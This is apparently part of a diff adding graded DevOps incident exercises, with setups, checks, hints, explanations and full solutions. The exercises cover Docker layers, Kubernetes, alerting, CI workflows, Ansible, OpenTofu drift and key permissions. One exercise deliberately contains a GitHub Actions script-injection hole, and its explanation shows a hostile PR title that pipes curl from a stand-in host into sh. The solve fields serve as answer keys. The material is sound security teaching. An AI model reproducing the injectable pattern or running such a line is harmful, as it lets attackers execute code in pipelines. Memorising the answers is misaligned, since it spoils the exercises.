+    leak=0
+    while IFS= read -r b; do
+      if grep -aq ghp_FakeTokenDoNotShip "$b" 2>/dev/null || tar -xOf "$b" 2>/dev/null | grep -aq ghp_FakeTokenDoNotShip; then leak=1; fi
+    done < <(find .scan -type f)
+    rm -rf .scan; [ $leak = 0 ]
+  hints:
+    - "docker history inc-secret   (every RUN and COPY is its own layer; deleting later doesn't remove it from the earlier one)"
+    - "RUN --mount=type=secret,id=token  makes the secret appear at /run/secrets/token for that one RUN only."
+    - "RUN adduser -D app   then   USER app"
+  fix: |
+    Each `COPY` and `RUN` makes a **layer**, and layers are only ever added. `RUN rm token.txt`
+    hides the file in the final view, but it's still in the layer from the `COPY`, and anyone with
+    the image can unpack it (`docker save` + `tar`, which is exactly what the check did).
+
+    Fixes:
+    - **BuildKit secrets**: `RUN --mount=type=secret,id=token sh fetch-deps.sh /run/secrets/token`.
+      The secret is mounted for that one command and never written to a layer. (A multi-stage
+      build that only copies the result into a clean final stage also works.)
+    - **Non-root**: create a user and switch with `USER`. If something breaks out of the app, it
+      lands as a nobody, not as root.
+
+    Scan your images in CI (Trivy, Grype) and rotate any token that ever made it into a layer.
+  solve: |
+    cd ~/incidents/secret-layer && cat > Dockerfile <<'D'
+    FROM alpine:3.22
+    WORKDIR /build
+    COPY deps.txt fetch-deps.sh ./
+    RUN --mount=type=secret,id=token sh fetch-deps.sh /run/secrets/token
+    RUN adduser -D app
+    USER app
+    CMD ["cat", "/opt/deps/installed.txt"]
+    D
+
+# ---------------- Kubernetes ----------------
+- id: pod-stuck
+  module: k8s
+  title: Never Ready
+  level: 2
+  par: 10
+  lab: k8s
+  alert: "KubeDeploymentReplicasMismatch: playground/inc-api 0/1 ready for 15m"
+  story: |
+    The deployment `inc-api` in the playground namespace never becomes Ready. It gets its mode
+    from the ConfigMap `inc-api-config`. Find what's wrong (there's more than one thing) and fix
+    the ConfigMap or the Deployment so `inc-api` is **1/1 Available**.
+  setup: |
+    kubectl delete deploy,cm,svc -l incident=pod-stuck --ignore-not-found --wait=true >/dev/null 2>&1
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: v1
+    kind: ConfigMap
+    metadata: {name: inc-api-config, labels: {incident: pod-stuck}}
+    data:
+      Mode: production
+    ---
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-api, labels: {incident: pod-stuck}}
+    spec:
+      replicas: 1
+      selector: {matchLabels: {app: inc-api}}
+      template:
+        metadata: {labels: {app: inc-api, incident: pod-stuck}}
+        spec:
+          containers:
+            - name: api
+              image: busybox:1.37
+              command: ["sh", "-c", "if [ \"$APP_MODE\" != prod ]; then echo \"unknown APP_MODE '$APP_MODE' (want prod)\"; exit 1; fi; mkdir -p /www; echo ok > /www/index.html; exec httpd -f -p 8080 -h /www"]
+              env:
+                - name: APP_MODE
+                  valueFrom: {configMapKeyRef: {name: inc-api-config, key: mode}}
+              readinessProbe: {httpGet: {path: /, port: 8080}, periodSeconds: 3}
+              resources: {requests: {cpu: 10m, memory: 16Mi}, limits: {memory: 32Mi}}
+    Y
+  check: |
+    kubectl rollout status deploy/inc-api --timeout=20s >/dev/null 2>&1 && [ "$(kubectl get deploy inc-api -o jsonpath='{.status.readyReplicas}')" = 1 ]
+  hints:
+    - "kubectl get pods -l app=inc-api, then kubectl describe pod -l app=inc-api   (read Events at the bottom)"
+    - "kubectl get cm inc-api-config -o yaml   (keys are case-sensitive). Then kubectl logs deploy/inc-api"
+    - "kubectl edit cm inc-api-config, then kubectl rollout restart deploy/inc-api (env is only read when a container starts)"
+  fix: |
+    Two problems, found in the two places to always look:
+    1. `describe` showed **CreateContainerConfigError**: the pod wanted key `mode`, but the
+       ConfigMap had `Mode`. Keys are case-sensitive.
+    2. Once it started, `logs` showed the app wanted `prod`, not `production`.
+
+    Remember: environment variables from a ConfigMap are read **only when the container starts**.
+    Changing the ConfigMap doesn't change running pods: `kubectl rollout restart` does.
+    Order of checks: `get` → `describe` (Events) → `logs` (and `logs --previous` after a crash).
+  solve: |
+    kubectl patch cm inc-api-config --type merge -p '{"data":{"mode":"prod"}}' >/dev/null && kubectl rollout restart deploy/inc-api >/dev/null && kubectl rollout status deploy/inc-api --timeout=60s >/dev/null
+
+- id: no-endpoints
+  module: k8s
+  boss: true
+  title: The Service with no endpoints
+  level: 3
+  par: 15
+  lab: k8s
+  alert: "Blackbox probe: inc-shop.playground returns 503"
+  story: |
+    `inc-shop` (a Deployment with 2 replicas and a Service, both in playground) should answer
+    `shop is up`. This asks the Service through the API server, and must print exactly that:
+
+    ```
+    $ kubectl get --raw /api/v1/namespaces/playground/services/inc-shop:80/proxy/
+    ```
+
+    It doesn't. Fix it so **both** replicas are Ready and the Service sends traffic to them.
+    Keep a readiness probe (just make it right), and don't change what the app serves.
+  setup: |
+    kubectl delete deploy,svc -l incident=no-endpoints --ignore-not-found --wait=true >/dev/null 2>&1
+    kubectl apply -f - >/dev/null <<'Y'
+    apiVersion: apps/v1
+    kind: Deployment
+    metadata: {name: inc-shop, labels: {incident: no-endpoints}}
+    spec:
+      replicas: 2
+      selector: {matchLabels: {app: shop-web}}
+      template:
+        metadata: {labels: {app: shop-web, incident: no-endpoints}}
+        spec:
+          containers:
+            - name: web
+              image: busybox:1.37
+              command: ["sh", "-c", "mkdir -p /www && echo 'shop is up' > /www/index.html && echo ok > /www/ready && exec httpd -f -p 8080 -h /www"]
+              ports: [{containerPort: 8080, name: http}]
+              readinessProbe: {httpGet: {path: /healthz, port: 8080}, periodSeconds: 3}
+              resources: {requests: {cpu: 10m, memory: 16Mi}, limits: {memory: 32Mi}}
+    ---
+    apiVersion: v1
+    kind: Service
+    metadata: {name: inc-shop, labels: {incident: no-endpoints}}
+    spec:
+      selector: {app: shopweb}
+      ports: [{port: 80, targetPort: 80}]
+    Y
+  check: |
+    [ "$(kubectl get --raw /api/v1/namespaces/playground/services/inc-shop:80/proxy/ 2>/dev/null)" = "shop is up" ] || exit 1
+    [ "$(kubectl get deploy inc-shop -o jsonpath='{.status.readyReplicas}')" = 2 ] || exit 1
+    [ -n "$(kubectl get deploy inc-shop -o jsonpath='{.spec.template.spec.containers[0].readinessProbe}')" ]
+  hints:
+    - "kubectl get endpointslices -l kubernetes.io/service-name=inc-shop   (empty = the Service found no Ready pods)"
+    - "Compare kubectl get svc inc-shop -o yaml (selector, targetPort) with the pod's labels and port: kubectl get pods --show-labels"
+    - "kubectl describe pod -l app=shop-web shows why they're not Ready. kubectl exec deploy/inc-shop -- ls /www shows what the app serves."
+  fix: |
+    A Service only sends traffic to pods that **match its selector**, **are Ready**, on the
+    **targetPort**. All three were wrong:
+    1. The readiness probe asked for `/healthz`, which the app doesn't serve (it has `/ready`), so
+       the pods were never Ready.
+    2. The selector said `shopweb`, the pods are labelled `shop-web`.
+    3. `targetPort: 80`, but the container listens on 8080.
+
+    `kubectl get endpointslices` is the fastest check: no endpoints means look at labels and
+    readiness. Endpoints but no answer means look at the port.
+  solve: |
+    kubectl patch deploy inc-shop --type json -p '[{"op":"replace","path":"/spec/template/spec/containers/0/readinessProbe/httpGet/path","value":"/ready"}]' >/dev/null \
+      && kubectl patch svc inc-shop --type merge -p '{"spec":{"selector":{"app":"shop-web"},"ports":[{"port":80,"targetPort":8080}]}}' >/dev/null \
+      && kubectl rollout status deploy/inc-shop --timeout=90s >/dev/null && sleep 3
+
+# ---------------- Observability ----------------
+- id: log-hunt
+  module: observe
+  title: Error spike at 14:00
+  level: 2
+  par: 10
+  lab: k8s
+  alert: "HighErrorRate: 5xx rate above 5% since 14:00"
+  story: |
+    `~/incidents/log-hunt/app.log` is an hour of JSON request logs, one request per line (fields
+    `time`, `path`, `status`, `ms`, `upstream`). There's a burst of server errors starting around 14:00.
+
+    Which **endpoint** is failing, and which **upstream** service is behind it? Write them on the
+    first line of `~/incidents/log-hunt/answer.txt`, separated by a space, like:
+
+    ```
+    /api/example billing
+    ```
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/log-hunt"; rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    python3 - <<'P'
+    import json, random
+    random.seed(1400)
+    paths = {"/": "web", "/api/cart": "carts", "/api/search": "search", "/api/checkout": "payments", "/api/login": "auth"}
+    with open("app.log", "w") as f:
+        for i in range(3000):
+            sec = 13 * 3600 + 30 * 60 + i * 1.2
+            h, m, s = int(sec // 3600), int(sec % 3600 // 60), sec % 60
+            path = random.choice(list(paths))
+            status, ms = 200, random.randint(5, 120)
+            spike = 14 * 3600 <= sec < 14 * 3600 + 10 * 60
+            if spike and path == "/api/checkout" and random.random() < 0.85:
+                status, ms = 502, random.randint(2900, 3100)
+            elif random.random() < 0.01:
+                status = random.choice([500, 503])
+            elif random.random() < 0.05:
+                status = 404
+            f.write(json.dumps({"time": f"2026-12-05T{h:02d}:{m:02d}:{s:06.3f}Z", "path": path, "status": status, "ms": ms, "upstream": paths[path]}) + "\n")
+    P
+  check: |
+    cd ~/incidents/log-hunt && [ "$(head -1 answer.txt 2>/dev/null | tr -s ' \t' ' ' | sed 's/^ //; s/ $//')" = "/api/checkout payments" ]
+  hints:
+    - "head -3 app.log | jq .   (see one request)"
+    - "jq -r 'select(.status >= 500) | .path' app.log | sort | uniq -c | sort -n"
+    - "Same idea with \"\\(.path) \\(.upstream)\", and look at .time and .ms for the errors too."
+  fix: |
+    Structured (JSON) logs make this a one-liner:
+    `jq -r 'select(.status >= 500) | "\(.path) \(.upstream)"' app.log | sort | uniq -c | sort -n`.
+    The few 500s and 503s scattered through the hour are background noise. The spike is 502s on
+    `/api/checkout`, all taking ~3 s: the **payments** upstream timing out, so the gateway gave up.
+
+    This is what Loki and LogQL do at scale (`sum by (path) (rate({app="shop"} | json | status >= 500 [5m]))`),
+    and why you log the upstream and the duration with every request.
+  solve: |
+    echo "/api/checkout payments" > ~/incidents/log-hunt/answer.txt
+
+- id: slo-burn
+  module: observe
+  boss: true
+  title: The alert that never fired
+  level: 3
+  par: 20
+  lab: k8s
+  alert: "Customer email: checkout broken all weekend. No page went out."
+  story: |
+    Two jobs in `~/incidents/slo-burn`:
+
+    **1. Fix `alerts.yaml`.** The `HighErrorRate` rule should fire when **more than 5%** of
+    requests fail **for 5 minutes**, and page on-call. The README says how paging is routed.
+    There are three mistakes.
+
+    **2. Do the SLO math.** `requests.csv` has 30 days of `date,requests,errors`. The SLO is
+    **99.5%** of requests succeed over the 30 days. Write `answer.txt` with two lines:
+    1. the percent of the error budget used, rounded to a whole number (just the number, e.g. `42`),
+    2. the date that burned the most budget (e.g. `2026-11-02`).
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/slo-burn"; rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    cat > README.md <<'R'
+    # Alert routing
+    Alertmanager pages on-call for alerts with the label severity: critical.
+    severity: warning goes to the #alerts channel only. Durations use Prometheus format: 30s, 5m, 1h.
+    R
+    cat > alerts.yaml <<'Y'
+    groups:
+      - name: shop
+        rules:
+          - alert: HighErrorRate
+            expr: sum(rate(http_requests_total{status=~"5.."}[5m])) / sum(rate(http_requests_total[5m])) < 0.05
+            for: 5 minutes
+            labels:
+              severity: page
+            annotations:
+              summary: "More than 5% of requests are failing"
+    Y
+    python3 - <<'P'
+    import random, datetime
+    random.seed(995)
+    d = datetime.date(2026, 11, 5)
+    with open("requests.csv", "w") as f:
+        f.write("date,requests,errors\n")
+        for i in range(30):
+            req = random.randint(90000, 110000)
+            err = int(req * random.uniform(0.0005, 0.002))
+            if i == 17:
+                err = int(req * 0.031)
+            f.write(f"{d + datetime.timedelta(days=i)},{req},{err}\n")
+    P
+  check: |
+    cd ~/incidents/slo-burn && python3 - <<'P'
+    import csv, re, sys, yaml
+    try:
+        r = yaml.safe_load(open("alerts.yaml"))["groups"][0]["rules"][0]
+        expr = " ".join(str(r["expr"]).split())
+        ok = re.search(r"\)\s*>\s*0?\.05\s*$", expr) and str(r.get("for")) in ("5m", "300s") and r["labels"]["severity"] == "critical"
+        rows = list(csv.DictReader(open("requests.csv")))
+        req = sum(int(x["requests"]) for x in rows); err = sum(int(x["errors"]) for x in rows)
+        used = round(100 * err / (req * 0.005))
+        worst = max(rows, key=lambda x: int(x["errors"]))["date"]
+        a = [l.strip() for l in open("answer.txt").read().split("\n") if l.strip()]
+        ok = ok and a[0].rstrip("%") == str(used) and a[1] == worst
+    except Exception:
+        ok = False
+    sys.exit(0 if ok else 1)
+    P
+  hints:
+    - "Read the rule out loud: 'fire when the error share is LESS than 5%'... is that right?"
+    - "Error budget = 0.5% of all requests in the 30 days. Used % = total errors / budget x 100."
+    - "python3 -c \"import csv; r=list(csv.DictReader(open('requests.csv'))); ...\"  or  awk -F, 'NR>1{q+=$2;e+=$3} END{print e/(q*0.005)*100}' requests.csv"
+  fix: |
+    The rule had three bugs, and each one alone stops a page:
+    - `< 0.05` fires when things are **fine** and stays silent when they're broken. Should be `> 0.05`.
+    - `for: 5 minutes` isn't a Prometheus duration (`5m`): Prometheus would refuse the whole rule
+      file, so **no** alerts in it would load. Run `promtool check rules` in CI.
+    - `severity: page` matched no route: Alertmanager only paged on `critical`.
+
+    The SLO math: 99.5% leaves an error budget of 0.5% of requests. One bad day (a 3% error rate)
+    burned most of the month's budget. That's the point of **burn-rate** alerts: page when the
+    budget is going fast, not on every blip. See the Google SRE workbook, "Alerting on SLOs".
+  solve: |
+    cd ~/incidents/slo-burn && sed -i 's/) < 0.05/) > 0.05/; s/for: 5 minutes/for: 5m/; s/severity: page/severity: critical/' alerts.yaml && python3 - <<'P'
+    import csv
+    rows = list(csv.DictReader(open("requests.csv")))
+    req = sum(int(x["requests"]) for x in rows); err = sum(int(x["errors"]) for x in rows)
+    open("answer.txt", "w").write(f"{round(100 * err / (req * 0.005))}\n{max(rows, key=lambda x: int(x['errors']))['date']}\n")
+    P
+
+# ---------------- CI/CD ----------------
+- id: red-pipeline
+  module: ci
+  title: Red on every push
+  level: 2
+  par: 10
+  lab: ci
+  alert: "GitHub Actions: workflow 'test' failed on main (12 times in a row)"
+  story: |
+    `~/incidents/red-pipeline/.github/workflows/test.yml` fails on every push. It has three
+    problems: one stops it from ever getting a runner, one installs the wrong Python, and one is a
+    security hole that lets anyone opening a pull request run commands in your pipeline.
+
+    Fix it so `actionlint` passes, the Python version really is 3.10, and the steps still
+    check out the code, set up Python and run the tests.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/red-pipeline"; rm -rf "$D"; mkdir -p "$D/.github/workflows"; cd "$D"
+    cat > .github/workflows/test.yml <<'Y'
+    name: test
+    on:
+      push:
+        branches: [main]
+      pull_request:
+    jobs:
+      test:
+        runs-on: ubuntu-lastest
+        steps:
+          - uses: actions/checkout@v4
+          - name: Set up Python
+            uses: actions/setup-python@v5
+            with:
+              python-version: 3.10
+          - name: Test
+            run: |
+              pip install -r requirements.txt
+              pytest
+          - name: Tell the author
+            if: failure()
+            run: echo "Tests failed for ${{ github.event.pull_request.title }}"
+    Y
+  check: |
+    cd ~/incidents/red-pipeline && actionlint -no-color .github/workflows/test.yml >/dev/null 2>&1 && python3 - <<'P'
+    import sys, yaml
+    w = yaml.safe_load(open(".github/workflows/test.yml"))
+    steps = w["jobs"]["test"]["steps"]
+    py = [s for s in steps if "setup-python" in str(s.get("uses", ""))]
+    ok = bool(py) and py[0].get("with", {}).get("python-version") == "3.10"
+    ok = ok and any("checkout" in str(s.get("uses", "")) for s in steps) and any("pytest" in str(s.get("run", "")) for s in steps)
+    sys.exit(0 if ok else 1)
+    P
+  hints:
+    - "actionlint .github/workflows/test.yml   (it explains two of the three)"
+    - "YAML reads 3.10 as the number 3.1. Quote it: \"3.10\""
+    - "Pass untrusted text through env:  env: { TITLE: \"${{ github.event.pull_request.title }}\" }  and use \"$TITLE\" in run."
+  fix: |
+    1. **`ubuntu-lastest`**: a typo in `runs-on` means no runner ever picks the job up. It just waits, then fails.
+    2. **`3.10` unquoted** is the YAML number 3.1, so setup-python installed Python 3.1. Always quote version numbers.
+    3. **Script injection**: `${{ github.event.pull_request.title }}` is pasted into the shell script
+       *before* it runs. A PR titled `"; curl evil.sh | sh; "` would run that command with
+       your workflow's permissions. Pass it in an `env:` variable instead.
+
+    Run `actionlint` locally or as the first step of CI. It catches all of this in a second.
+  solve: |
+    cd ~/incidents/red-pipeline && python3 - <<'P'
+    p = ".github/workflows/test.yml"; s = open(p).read()
+    s = s.replace("ubuntu-lastest", "ubuntu-latest").replace("python-version: 3.10", 'python-version: "3.10"')
+    s = s.replace('        run: echo "Tests failed for ${{ github.event.pull_request.title }}"',
+                  '        env:\n          TITLE: ${{ github.event.pull_request.title }}\n        run: echo "Tests failed for $TITLE"')
+    open(p, "w").write(s)
+    P
+
+- id: ship-it
+  module: ci
+  boss: true
+  title: The pipeline that ships broken builds
+  level: 3
+  par: 20
+  lab: ci
+  alert: "Pis can't pull the new image: 'no matching manifest for linux/arm64'"
+  story: |
+    `~/incidents/ship-it/.github/workflows/release.yml` builds and pushes the app's image to GHCR.
+    Last night it pushed an image whose tests had failed, and the Pis couldn't even run it.
+
+    Make it a real release pipeline:
+    - only runs on pushes to **main**,
+    - the build job **waits for the test job** (and doesn't run if tests fail),
+    - builds for **linux/amd64 and linux/arm64** (the Pis), with QEMU set up for that,
+    - tags the image with the **commit SHA** as well as `latest`,
+    - has the **permissions** it needs to push packages (and reads the repo contents),
+    - passes `actionlint`.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/ship-it"; rm -rf "$D"; mkdir -p "$D/.github/workflows"; cd "$D"
+    cat > .github/workflows/release.yml <<'Y'
+    name: release
+    on: push
+    jobs:
+      build:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+          - uses: docker/setup-buildx-action@v3
+          - uses: docker/login-action@v3
+            with:
+              registry: ghcr.io
+              username: ${{ github.actor }}
+              password: ${{ secrets.GITHUB_TOKEN }}
+          - uses: docker/build-push-action@v6
+            with:
+              push: true
+              platforms: linux/amd64
+              tags: ghcr.io/me/shop:latest
+      test:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+          - run: make test
+    Y
+  check: |
+    cd ~/incidents/ship-it && actionlint -no-color .github/workflows/release.yml >/dev/null 2>&1 && python3 - <<'P'
+    import sys, yaml
+    w = yaml.safe_load(open(".github/workflows/release.yml"))
+    on = w.get("on", w.get(True))
+    push = on.get("push") if isinstance(on, dict) else None
+    ok = isinstance(push, dict) and "main" in (push.get("branches") or [])
+    b = w["jobs"]["build"]
+    needs = b.get("needs", [])
+    ok = ok and "test" in ([needs] if isinstance(needs, str) else needs)
+    steps = b["steps"]
+    bp = [s for s in steps if "build-push-action" in str(s.get("uses", ""))]
+    wi = bp[0].get("with", {}) if bp else {}
+    plats = str(wi.get("platforms", ""))
+    ok = ok and "linux/amd64" in plats and "linux/arm64" in plats
+    ok = ok and any("setup-qemu-action" in str(s.get("uses", "")) for s in steps)
+    ok = ok and "github.sha" in str(wi.get("tags", "")) and "latest" in str(wi.get("tags", ""))
+    perms = b.get("permissions") or w.get("permissions") or {}
+    ok = ok and isinstance(perms, dict) and perms.get("packages") == "write" and perms.get("contents") in ("read", "write")
+    sys.exit(0 if ok else 1)
+    P
+  hints:
+    - "on: { push: { branches: [main] } }   and   build: needs: test"
+    - "docker/setup-qemu-action@v3 before buildx, then platforms: linux/amd64,linux/arm64"
+    - "tags can be a list: ghcr.io/me/shop:latest and ghcr.io/me/shop:${{ github.sha }}. permissions: { contents: read, packages: write }"
+  fix: |
+    - **`needs: test`** is what makes it a *pipeline*: jobs run in parallel unless you say otherwise,
+      so the image was built and pushed while the tests were still running (and failing).
+    - **Multi-arch**: GitHub's runners are amd64 and your Pis are arm64. QEMU + buildx build both
+      and push one tag that works on each.
+    - **SHA tags**: `latest` moves. A tag per commit means you can roll back to exactly what ran
+      before (and Argo CD / your deployments can pin it).
+    - **permissions**: `GITHUB_TOKEN` gets least privilege. Ask for `packages: write` only where you push.
+    - **Branches**: only main ships. Other branches should test, not release.
+  solve: |
+    cd ~/incidents/ship-it && cat > .github/workflows/release.yml <<'Y'
+    name: release
+    on:
+      push:
+        branches: [main]
+    permissions:
+      contents: read
+      packages: write
+    jobs:
+      test:
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+          - run: make test
+      build:
+        needs: test
+        runs-on: ubuntu-latest
+        steps:
+          - uses: actions/checkout@v4
+          - uses: docker/setup-qemu-action@v3
+          - uses: docker/setup-buildx-action@v3
+          - uses: docker/login-action@v3
+            with:
+              registry: ghcr.io
+              username: ${{ github.actor }}
+              password: ${{ secrets.GITHUB_TOKEN }}
+          - uses: docker/build-push-action@v6
+            with:
+              push: true
+              platforms: linux/amd64,linux/arm64
+              tags: |
+                ghcr.io/me/shop:latest
+                ghcr.io/me/shop:${{ github.sha }}
+    Y
+
+# ---------------- Infrastructure as Code ----------------
+- id: not-idempotent
+  module: iac
+  title: changed=1 every single run
+  level: 2
+  par: 12
+  lab: iac
+  alert: "Ansible run on web-1: 0 hosts matched, and access.conf has 214 duplicate lines"
+  story: |
+    In `~/incidents/not-idempotent`:
+
+    ```
+    $ ansible-playbook -i inventory.ini site.yml
+    ```
+
+    It currently does nothing at all. Once it runs, it has two more bugs. Fix `site.yml` so that:
+    - it runs against the host in the inventory,
+    - `out/site/app.conf` ends up with mode **0644**,
+    - `out/site/access.conf` has the line `allow app` **exactly once**, however many times it runs,
+    - a second run reports **changed=0** (idempotent).
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/not-idempotent"; rm -rf "$D"; mkdir -p "$D"; cd "$D"
+    cat > inventory.ini <<'I'
+    [webservers]
+    web-1 ansible_connection=local ansible_python_interpreter=/usr/bin/python3
+    I
+    cat > site.yml <<'Y'
+    - name: Configure the web server
+      hosts: webserver
+      gather_facts: false
+      vars:
+        root: "{{ playbook_dir }}/out"
+      tasks:
+        - name: Site folder
+          ansible.builtin.file:
+            path: "{{ root }}/site"
+            state: directory
+            mode: "0755"
+        - name: App config
+          ansible.builtin.copy:
+            dest: "{{ root }}/site/app.conf"
+            content: "port=8080\n"
+            mode: 644
+        - name: Allow the app user
+          ansible.builtin.shell: echo "allow app" >> {{ root }}/site/access.conf
+    Y
+  check: |
+    cd ~/incidents/not-idempotent || exit 1
+    rm -rf out
+    ansible-playbook -i inventory.ini site.yml >/dev/null 2>&1 || exit 1
+    out=$(ansible-playbook -i inventory.ini site.yml 2>&1) || exit 1
+    echo "$out" | grep -Eq 'ok=[1-9][0-9]* +changed=0 ' || exit 1
+    [ "$(stat -c %a out/site/app.conf)" = 644 ] && [ "$(grep -cx 'allow app' out/site/access.conf)" = 1 ]
+  hints:
+    - "Read the first run's output: 'skipping: no hosts matched'. Compare hosts: with the [group] in inventory.ini."
+    - "stat -c %a out/site/app.conf   ... mode: 644 without quotes is the decimal number 644 = octal 1204."
+    - "ansible.builtin.lineinfile with path, line: allow app, create: true   instead of shell >>"
+  fix: |
+    1. **`hosts: webserver`** vs the inventory group **`webservers`**: Ansible just skips with
+       "no hosts matched" and exits 0. Watch the PLAY RECAP: no hosts listed means nothing ran.
+    2. **`mode: 644`** unquoted is the *decimal* 644, which is octal 1204 (sticky bit, owner write-only).
+       Always quote modes: `"0644"`.
+    3. **`shell: echo >>`** appends again on every run. Idempotent modules (`lineinfile`, `copy`,
+       `template`) describe the end state, so the second run has nothing to do: `changed=0`.
+
+    Idempotency is the whole point of IaC: you can run it any time, and it only changes what's different.
+  solve: |
+    cd ~/incidents/not-idempotent && python3 - <<'P'
+    s = open("site.yml").read()
+    s = s.replace("hosts: webserver\n", "hosts: webservers\n").replace("mode: 644", 'mode: "0644"')
+    s = s.replace('      ansible.builtin.shell: echo "allow app" >> {{ root }}/site/access.conf',
+                  '      ansible.builtin.lineinfile:\n        path: "{{ root }}/site/access.conf"\n        line: allow app\n        create: true\n        mode: "0644"')
+    open("site.yml", "w").write(s)
+    P
+
+- id: tofu-drift
+  module: iac
+  boss: true
+  title: Someone fixed it by hand
+  level: 3
+  par: 20
+  lab: iac
+  alert: "tofu plan on infra: 2 to add, 0 to change, 1 to destroy (nobody touched the code)"
+  story: |
+    `~/incidents/tofu-drift/infra` manages one server config file per site with OpenTofu
+    (it's already applied). Overnight, someone edited files on the "server" (`out/`) by hand.
+    The team has decided:
+
+    - **dnd** stays on port 5050. The hand edit to `out/dnd.conf` was a mistake: undo it.
+    - **shop** moved to port **8082** by hand, and that's staying. Put it in the code.
+    - **blog** is retired: its file must be gone.
+    - Add a new site **jelly** on port **8096**.
+
+    Done means: `tofu plan` says **No changes**, the files in `out/` match the list above, and the
+    state only holds those three sites.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/tofu-drift"; rm -rf "$D"; mkdir -p "$D/infra"; cd "$D/infra"
+    export TF_PLUGIN_CACHE_DIR="$HOME/.tofu-plugin-cache"; mkdir -p "$TF_PLUGIN_CACHE_DIR"
+    cat > main.tf <<'T'
+    terraform {
+      required_providers {
+        local = { source = "hashicorp/local", version = "~> 2.5" }
+      }
+    }
+
+    # One config file per site: name -> port.
+    variable "sites" {
+      type = map(number)
+      default = {
+        blog = 8080
+        dnd  = 5050
+        shop = 8081
+      }
+    }
+
+    resource "local_file" "site" {
+      for_each        = var.sites
+      filename        = "${path.module}/out/${each.key}.conf"
+      content         = "server_name ${each.key}.local;\nlisten ${each.value};\n"
+      file_permission = "0644"
+    }
+    T
+    tofu init -input=false -no-color >/dev/null
+    tofu apply -auto-approve -input=false -no-color >/dev/null
+    printf 'server_name dnd.local;\nlisten 5050;\n# hotfix 2am, revert later\nlisten 5051;\n' > out/dnd.conf
+    printf 'server_name shop.local;\nlisten 8082;\n' > out/shop.conf
+  check: |
+    cd ~/incidents/tofu-drift/infra || exit 1
+    tofu plan -detailed-exitcode -input=false -no-color -lock=false >/dev/null 2>&1 || exit 1
+    [ ! -e out/blog.conf ] && [ "$(cat out/dnd.conf)" = "$(printf 'server_name dnd.local;\nlisten 5050;')" ] || exit 1
+    grep -qx 'listen 8082;' out/shop.conf && grep -qx 'listen 8096;' out/jelly.conf && grep -qx 'server_name jelly.local;' out/jelly.conf || exit 1
+    [ "$(tofu state list 2>/dev/null | sort | tr '\n' ' ')" = 'local_file.site["dnd"] local_file.site["jelly"] local_file.site["shop"] ' ]
+  hints:
+    - "tofu plan   (read it: what does it want to put back, and why?)"
+    - "Change the default map in main.tf: no blog, shop = 8082, add jelly = 8096."
+    - "tofu apply puts dnd back the way the code says. Then tofu plan should say No changes."
+  fix: |
+    **Drift** is when the real world stops matching the code. `tofu plan` compares three things:
+    your code, the state file (what tofu last did) and reality (what's really there now).
+
+    Some drift you **revert** (the 2am dnd hotfix: apply puts it back), some you **adopt**
+    (shop on 8082: change the code to match, so the next apply doesn't undo it). Removing `blog`
+    from the code makes tofu destroy it. That's how you retire things cleanly, with a plan to review first.
+
+    Run `tofu plan` on a schedule (or in CI) and alert when it isn't "No changes": that's drift detection.
+  solve: |
+    cd ~/incidents/tofu-drift/infra && python3 - <<'P'
+    s = open("main.tf").read()
+    s = s.replace("    blog = 8080\n    dnd  = 5050\n    shop = 8081\n", "    dnd   = 5050\n    shop  = 8082\n    jelly = 8096\n")
+    open("main.tf", "w").write(s)
+    P
+    tofu apply -auto-approve -input=false -no-color >/dev/null
+
+# ---------------- Security ----------------
+- id: key-perms
+  module: security
+  title: The audit finding
+  level: 1
+  par: 10
+  lab: security
+  alert: "Security audit: 3 findings on the deploy account (due Friday)"
+  story: |
+    The audit looked at `~/incidents/key-perms/deploy` and found:
+    1. The SSH private key `.ssh/id_ed25519` can be read and written by anyone (and so can `.ssh`).
+    2. The database password is **hard-coded** in `deploy.sh`.
+    3. `.env` (which holds the password) is readable by everyone.
+
+    Fix all three: the key **600**, `.ssh` **700**, `.env` **600**. `deploy.sh` must read
+    `DB_PASSWORD` from the environment, print the same line as now, and **fail** (non-zero exit)
+    if `DB_PASSWORD` isn't set.
+  setup: |
+    set -e; : "${HOME:?}"
+    D="$HOME/incidents/key-perms"; rm -rf "$D"; mkdir -p "$D/deploy/.ssh"; cd "$D/deploy"
+    ssh-keygen -q -t ed25519 -N '' -C deploy@ci -f .ssh/id_ed25519
+    chmod 666 .ssh/id_ed25519; chmod 777 .ssh
+    cat > deploy.sh <<'S'
+    #!/bin/bash
+    # Deploys the site.
+    DB_PASSWORD="Summer2026!"
+    echo "deploying with a password of length ${#DB_PASSWORD}"
+    S
+    printf 'DB_PASSWORD=Summer2026!\n' > .env; chmod 644 .env
+  check: |
+    cd ~/incidents/key-perms/deploy || exit 1
+    mode() { local m; m=$(stat -c %a "$1"); echo "${m: -3}"; }    # last 3 digits: /work folders carry a setgid bit
+    [ "$(mode .ssh)" = 700 ] && [ "$(mode .ssh/id_ed25519)" = 600 ] && [ "$(mode .env)" = 600 ] || exit 1
+    ! grep -q 'Summer2026' deploy.sh || exit 1
+    [ "$(DB_PASSWORD=abc bash deploy.sh 2>/dev/null)" = "deploying with a password of length 3" ] || exit 1
+    ! env -u DB_PASSWORD bash deploy.sh >/dev/null 2>&1 && ssh-keygen -y -f .ssh/id_ed25519 >/dev/null 2>&1
+  hints:
+    - "ls -la ~/incidents/key-perms/deploy ~/incidents/key-perms/deploy/.ssh"
+    - "chmod 700 .ssh; chmod 600 .ssh/id_ed25519 .env"
+    - ": \"${DB_PASSWORD:?DB_PASSWORD is not set}\"   stops the script with an error when it's missing."
+  fix: |
+    - **SSH keys**: `ssh` itself refuses a private key that others can read ("UNPROTECTED PRIVATE
+      KEY FILE!"). 600 for the key, 700 for `~/.ssh`.
+    - **No secrets in code**: anything in a script ends up in git, in backups, in screenshots.
